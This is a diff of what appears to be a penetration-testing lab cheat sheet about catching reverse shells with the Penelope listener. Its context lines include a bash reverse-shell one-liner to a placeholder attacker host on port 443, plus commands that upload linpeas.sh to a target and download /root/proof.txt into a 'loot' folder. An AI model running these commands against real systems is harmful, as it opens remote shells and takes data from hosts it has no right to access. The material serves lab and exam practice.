@@ -761,7 +761,7 @@ bash -c 'bash -i >& /dev/tcp/<KALI>/443 0>&1'
 ss -ltnp | grep <port>`,
     alive: "Penelope prints a session and a prompt. The shell survives a directory change and you can use its download/upload menu.",
     dead: "Listener up, nothing connects. The command never ran, or LHOST is your VPN IP written wrong. Do not blame the exploit.",
-    next: "The Listener card on this page starts Penelope and can type the menu for you. Copy the line if you want it in your own terminal. id or whoami before any privesc.",
+    next: "Copy the line from the Penelope card into your own terminal. F12 opens the menu. id or whoami before any privesc.",
   },
   {
     id: "sh-penelope-sheet",
@@ -785,8 +785,8 @@ penelope -O -c <target> -p 4444
 # MENU
 sessions
 interact 1
-upload /home/kali/linpeas.sh /tmp/linpeas.sh
-download /root/proof.txt /home/kali/exam/loot/proof.txt
+upload /home/kali/linpeas.sh
+download /root/proof.txt
 upgrade
 spawn
 payloads
